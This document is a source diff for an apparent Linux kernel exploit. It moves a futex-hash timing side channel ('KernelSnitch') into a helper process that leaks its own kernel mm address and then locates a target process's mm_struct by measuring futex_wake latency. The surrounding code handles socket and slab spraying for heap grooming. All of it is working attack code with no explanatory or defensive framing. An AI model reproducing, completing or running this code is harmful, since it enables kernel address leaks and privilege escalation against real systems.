@@ -54,27 +54,39 @@ static int g_parent_cpu = 3;
 static int g_max_dgrams = 1536;
 static int g_probe_warm = 0;
 
-/* ---- cheap mm-page oracle ---------------------------------------------
+/* ---- cheap mm-page oracle (helper process) ----------------------------
  * KernelSnitch pile = N futex waiters that fill one global hash bucket;
  * any futex_wake whose key hashes to that bucket walks the whole waiter
- * list and is slow.  If we know the parent's own mm address (leaked once
- * at startup by running ks_worker in the parent), we can compute, for a
- * candidate mm address M_cand, a parent-mmap address A such that
- * ks_hash(M_parent, A) == ks_hash(M_cand, P_child).  Measuring futex_wake(A)
- * therefore tells us whether the child's pile bucket equals that of
- * candidate M_cand -- i.e. whether the child's mm is at M_cand.
+ * list and is slow.  A helper process H leaks its own mm once at startup
+ * (ks_worker in H); then for a candidate mm address M_cand it can compute
+ * a mapped address A in H's own mm with
+ *     ks_hash(M_H, A) == ks_hash(M_cand, P_child)
+ * and measure futex_wake(A).  Slow => the target child's pile bucket equals
+ * that candidate's bucket => the child's mm is at M_cand.
  * Two independent pile addresses (P1/P2) remove hash-collision false hits.
+ * H does all 2048-thread work so the parent's fork() stays cheap.
  * --------------------------------------------------------------------- */
 #define O_PILE_VA1      0x6000000000ull
 #define O_PILE_VA2      0x6000001000ull
 
 struct oshm { volatile int ready, done, made; };
-static uint64_t g_parent_mm;
-static uint64_t g_opage;
+struct hshm {
+    volatile int ready;
+    volatile uint64_t mm;
+    volatile int model_ok;
+    volatile int selftest;
+    volatile int st_hit, st_j;
+    volatile uint64_t st_fast, st_max1, st_max2;
+    volatile int req, resp;
+    volatile uint64_t S;
+    volatile int hit, hit_j;
+    volatile uint64_t fast, max1, max2;
+};
+static struct hshm *g_h;
 static int g_sweep = 0, g_sweep_rounds = 40, g_sweep_step = 18, g_sweep_jump = 400;
-static int g_oracle_threads = 1024;
+static int g_oracle_threads = 1024, g_oracle_selftest = 0;
 
-static uint32_t *g_o_p1, *g_o_p2;
+static uint64_t g_hmm, g_hpage; /* helper-local: H's mm and a mapped page */
 static volatile int g_o_quit, g_o_ready;
 
 static void *o_waiter(void *arg) {
@@ -82,6 +94,29 @@ static void *o_waiter(void *arg) {
     __atomic_add_fetch(&g_o_ready, 1, __ATOMIC_RELEASE);
     while (!g_o_quit) futex_wake(p, FUTEX_WAIT_PRIVATE, 0);
     return NULL;
+}
+
+static int pile_build(uint32_t *a1, uint32_t *a2, int nthreads, pthread_t *tids) {
+    g_o_quit = 0;
+    __atomic_store_n(&g_o_ready, 0, __ATOMIC_RELEASE);
+    pthread_attr_t attr;
+    pthread_attr_init(&attr);
+    pthread_attr_setstacksize(&attr, 32768);
+    int made = 0, half = nthreads / 2;
+    for (; made < nthreads; made++)
+        if (pthread_create(&tids[made], &attr, o_waiter,
+                           (void *)(made < half ? a1 : a2))) break;
+    pthread_attr_destroy(&attr);
+    while (__atomic_load_n(&g_o_ready, __ATOMIC_ACQUIRE) != (unsigned)made)
+        sched_yield();
+    return made;
+}
+
+static void pile_teardown(uint32_t *a1, uint32_t *a2, pthread_t *tids, int made) {
+    g_o_quit = 1;
+    futex_wake(a1, FUTEX_WAKE_PRIVATE, 0x7fffffff);
+    futex_wake(a2, FUTEX_WAKE_PRIVATE, 0x7fffffff);
+    for (int i = 0; i < made; i++) pthread_join(tids[i], NULL);
 }
 
 static pid_t oracle_spawn(struct oshm *sh, int nthreads) {
@@ -96,38 +131,28 @@ static pid_t oracle_spawn(struct oshm *sh, int nthreads) {
                         MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
     if (a1 == MAP_FAILED || a2 == MAP_FAILED) _exit(1);
     *a1 = 0; *a2 = 0;
-    g_o_p1 = a1; g_o_p2 = a2; g_o_quit = 0; g_o_ready = 0;
-    pthread_attr_t attr;
-    pthread_attr_init(&attr);
-    pthread_attr_setstacksize(&attr, 32768);
     pthread_t *tids = calloc((size_t)nthreads, sizeof(*tids));
-    int made = 0, half = nthreads / 2;
-    for (; made < nthreads; made++)
-        if (pthread_create(&tids[made], &attr, o_waiter,
-                           (void *)(made < half ? a1 : a2))) break;
-    pthread_attr_destroy(&attr);
-    while (__atomic_load_n(&g_o_ready, __ATOMIC_ACQUIRE) != made) sched_yield();
+    int made = pile_build(a1, a2, nthreads, tids);
     usleep(80000);
     sh->made = made;
     __atomic_store_n(&sh->ready, 1, __ATOMIC_RELEASE);
     while (!__atomic_load_n(&sh->done, __ATOMIC_ACQUIRE)) usleep(1000);
-    g_o_quit = 1;
-    futex_wake(a1, FUTEX_WAKE_PRIVATE, 0x7fffffff);
-    futex_wake(a2, FUTEX_WAKE_PRIVATE, 0x7fffffff);
-    for (int i = 0; i < made; i++) pthread_join(tids[i], NULL);
+    pile_teardown(a1, a2, tids, made);
     /* keep the mm alive so this process stays a regular sleeper */
     for (;;) pause();
 }
 
 static uint64_t oracle_find(uint64_t bucket) {
     for (uint64_t off = 0; off < 4096; off++) {
-        uint64_t a = g_opage + off;
-        if (ks_hash(g_parent_mm, a) == bucket) return a;
+        uint64_t a = g_hpage + off;
+        if (ks_hash(g_hmm, a) == bucket) return a;
     }
     return 0;
 }
 
-static int oracle_measure(uint64_t S, int *hit_j, uint64_t *fast_ns) {
+/* runs inside H: is the pile-holding child's mm inside page S? */
+static int oracle_measure_core(uint64_t S, int *hit_j, uint64_t *fast_ns,
+                               uint64_t *out_max1, uint64_t *out_max2) {
     uint64_t A1[MM_OBJS], A2[MM_OBJS];
     uint32_t B1[MM_OBJS], B2[MM_OBJS];
     *hit_j = -1;
@@ -138,16 +163,15 @@ static int oracle_measure(uint64_t S, int *hit_j, uint64_t *fast_ns) {
         A1[j] = oracle_find(B1[j]);
         A2[j] = oracle_find(B2[j]);
     }
-    /* baseline: min over a few buckets that collide with no candidate */
     uint64_t tf = ~0ull;
     int nb = 0;
     for (uint64_t off = 0; off < 4096 && nb < 6; off++) {
-        uint32_t b = ks_hash(g_parent_mm, g_opage + off);
+        uint32_t b = ks_hash(g_hmm, g_hpage + off);
         int clash = 0;
         for (unsigned j = 0; j < MM_OBJS; j++)
             if (B1[j] == b || B2[j] == b) { clash = 1; break; }
         if (clash) continue;
-        uint64_t v = ks_measure((uint32_t *)(g_opage + off));
+        uint64_t v = ks_measure((uint32_t *)(g_hpage + off));
         if (v < tf) tf = v;
         nb++;
     }
@@ -164,11 +188,69 @@ static int oracle_measure(uint64_t S, int *hit_j, uint64_t *fast_ns) {
         if (m2 > max2) max2 = m2;
         if (m1 > thr && m2 > thr) { hit = 1; *hit_j = (int)j; }
     }
-    printf("[rc] oracle fast=%llu thr=%llu max1=%llu max2=%llu\n",
-           (unsigned long long)tf, (unsigned long long)thr,
-           (unsigned long long)max1, (unsigned long long)max2);
-    fflush(stdout);
+    *out_max1 = max1;
+    *out_max2 = max2;
     return hit;
+}
+
+static void helper_main(struct hshm *h) {
+    prctl(PR_SET_PDEATHSIG, SIGKILL, 0, 0, 0);
+    if (getppid() == 1) _exit(0);
+    pin_cpu(g_cpu);
+    struct ks_out lo;
+    memset(&lo, 0, sizeof lo);
+    ks_worker(&lo);
+    g_hmm = lo.mm;
+    if (g_pile) futex_wake(g_pile, FUTEX_WAKE_PRIVATE, 0x7fffffff);
+    usleep(150000);
+    if (g_arena) {
+        g_hpage = ((uint64_t)(uintptr_t)g_arena) + 4096;
+        g_arena[4096] = 1;
+    }
+    h->mm = lo.mm;
+    h->model_ok = lo.model_ok;
+    if (lo.mm && lo.model_ok == 1 && h->selftest) {
+        uint32_t *a1 = mmap((void *)O_PILE_VA1, 4096, PROT_READ | PROT_WRITE,
+                            MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+        uint32_t *a2 = mmap((void *)O_PILE_VA2, 4096, PROT_READ | PROT_WRITE,
+                            MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+        if (a1 != MAP_FAILED && a2 != MAP_FAILED) {
+            *a1 = 0; *a2 = 0;
+            pthread_t *tids = calloc((size_t)g_oracle_threads, sizeof(*tids));
+            int made = pile_build(a1, a2, g_oracle_threads, tids);
+            usleep(80000);
+            int hj = -1;
+            uint64_t tf = 0, m1 = 0, m2 = 0;
+            int hit = oracle_measure_core(g_hmm & ~(SLAB_BYTES - 1), &hj, &tf, &m1, &m2);
+            h->st_hit = hit; h->st_j = hj; h->st_fast = tf;
+            h->st_max1 = m1; h->st_max2 = m2;
+            pile_teardown(a1, a2, tids, made);
+            free(tids);
+        }
+    }
+    __atomic_store_n(&h->ready, 1, __ATOMIC_RELEASE);
+    int last = 0;
+    for (;;) {
+        int r = __atomic_load_n(&h->req, __ATOMIC_ACQUIRE);
+        if (r == last) { usleep(300); continue; }
+        last = r;
+        int hj = -1;
+        uint64_t tf = 0, m1 = 0, m2 = 0;
+        int hit = oracle_measure_core(h->S, &hj, &tf, &m1, &m2);
+        h->hit = hit; h->hit_j = hj; h->fast = tf; h->max1 = m1; h->max2 = m2;
+        __atomic_store_n(&h->resp, r, __ATOMIC_RELEASE);
+    }
+}
+
+static int helper_oracle(uint64_t S, int *hit_j, uint64_t *fast,
+                         uint64_t *m1, uint64_t *m2) {
+    g_h->S = S;
+    __atomic_thread_fence(__ATOMIC_RELEASE);
+    int r = g_h->req + 1;
+    __atomic_store_n(&g_h->req, r, __ATOMIC_RELEASE);
+    while (__atomic_load_n(&g_h->resp, __ATOMIC_ACQUIRE) != r) usleep(200);
+    *hit_j = g_h->hit_j; *fast = g_h->fast; *m1 = g_h->max1; *m2 = g_h->max2;
+    return g_h->hit;
 }
 
 static int g_bv[RC_MAX_SOCKS][2]; /* burst: exactly 1 dgram each */
@@ -239,6 +321,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--sweep-step") && i + 1 < argc) g_sweep_step = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--sweep-jump") && i + 1 < argc) g_sweep_jump = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--oracle-threads") && i + 1 < argc) g_oracle_threads = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--oracle-selftest")) g_oracle_selftest = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -268,26 +351,36 @@ int main(int argc, char **argv) {
     if (o == MAP_FAILED) { printf("[rc] mmap out failed\n"); return 1; }
     memset(o, 0, 4096);
 
-    /* ---- 0. parent mm leak (needed by --sweep oracle) ----------------- */
+    /* ---- 0. helper process: leaks its own mm, serves oracle queries --- */
     if (g_sweep) {
-        struct ks_out lo;
-        memset(&lo, 0, sizeof lo);
-        printf("[rc] leaking parent mm for oracle ...\n");
+        g_h = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+                   MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+        if (g_h == MAP_FAILED) { printf("[rc] hshm mmap failed\n"); return 1; }
+        memset(g_h, 0, 4096);
+        g_h->selftest = g_oracle_selftest;
+        printf("[rc] starting oracle helper (leak own mm%s) ...\n",
+               g_oracle_selftest ? " + selftest" : "");
         fflush(stdout);
-        ks_worker(&lo);
-        g_parent_mm = lo.mm;
-        if (g_pile) futex_wake(g_pile, FUTEX_WAKE_PRIVATE, 0x7fffffff);
-        usleep(200000);
-        pin_cpu(g_parent_cpu);
-        g_opage = ((uint64_t)(uintptr_t)g_arena) + 4096;
-        if (g_arena) g_arena[4096] = 1;
-        printf("[rc] parent mm=%#llx model_ok=%d opage=%#llx t=%llums\n",
-               (unsigned long long)g_parent_mm, lo.model_ok,
-               (unsigned long long)g_opage,
+        pid_t hp = fork();
+        if (hp == 0) { helper_main(g_h); _exit(0); }
+        int hw = 0;
+        while (!__atomic_load_n(&g_h->ready, __ATOMIC_ACQUIRE) && hw++ < 120000)
+            usleep(1000);
+        printf("[rc] helper mm=%#llx model_ok=%d ready=%d t=%llums\n",
+               (unsigned long long)g_h->mm, g_h->model_ok,
+               __atomic_load_n(&g_h->ready, __ATOMIC_ACQUIRE),
                (unsigned long long)(now_ms() - t0));
+        if (g_oracle_selftest)
+            printf("[rc] selftest hit=%d j=%d (expect hit=1 j=%llu) fast=%llu max1=%llu max2=%llu\n",
+                   g_h->st_hit, g_h->st_j,
+                   (unsigned long long)((g_h->mm & (SLAB_BYTES - 1)) / MM_STRIDE),
+                   (unsigned long long)g_h->st_fast,
+                   (unsigned long long)g_h->st_max1,
+                   (unsigned long long)g_h->st_max2);
         fflush(stdout);
-        if (!g_parent_mm || lo.model_ok != 1) {
-            printf("[rc] parent leak failed -> abort\n");
+        if (!g_h->mm || g_h->model_ok != 1 ||
+            !__atomic_load_n(&g_h->ready, __ATOMIC_ACQUIRE)) {
+            printf("[rc] helper leak failed -> abort\n");
             return 1;
         }
     }
@@ -446,11 +539,13 @@ int main(int argc, char **argv) {
                 break;
             }
             int hitj = -1;
-            uint64_t fast = 0;
-            int hit = oracle_measure(S, &hitj, &fast);
+            uint64_t fast = 0, om1 = 0, om2 = 0;
+            int hit = helper_oracle(S, &hitj, &fast, &om1, &om2);
             total += 1;
-            printf("[rc] sweep r=%d alloc=%d made=%d hit=%d j=%d t=%llums\n",
+            printf("[rc] sweep r=%d alloc=%d made=%d hit=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
                    r, total, sh->made, hit, hitj,
+                   (unsigned long long)fast, (unsigned long long)om1,
+                   (unsigned long long)om2,
                    (unsigned long long)(now_ms() - t0));
             fflush(stdout);
             __atomic_store_n(&sh->done, 1, __ATOMIC_RELEASE);
